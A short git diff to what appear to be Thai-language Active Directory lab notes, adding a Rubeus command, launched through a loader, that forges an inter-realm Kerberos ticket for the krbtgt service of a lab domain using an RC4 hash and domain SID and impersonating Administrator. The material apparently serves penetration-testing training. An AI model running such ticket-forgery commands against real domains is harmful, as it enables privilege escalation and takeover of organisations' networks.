@@ -98,6 +98,11 @@ C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args evasive-silver /servic
 ```powershell
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args evasive-silver /service:krbtgt/eurocorp.local /domain:eurocorp.local /rc4:8dcfee918b47ef114e831d49b53b7704 /sid:S-1-5-21-719815819-3726368948-3917688648 /ldap /user:Administrator /nowrap
 ```
+
+```powershell
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args evasive-silver /service:krbtgt/DOLLARCORP.MONEYCORP.LOCAL /rc4:163373571e6c3e09673010fd60accdf0 /sid:S-1-5-21-719815819-3726368948-3917688648 /ldap /user:Administrator /nowrap
+```
+
 ค่าสำคัญครับ
 
 ```
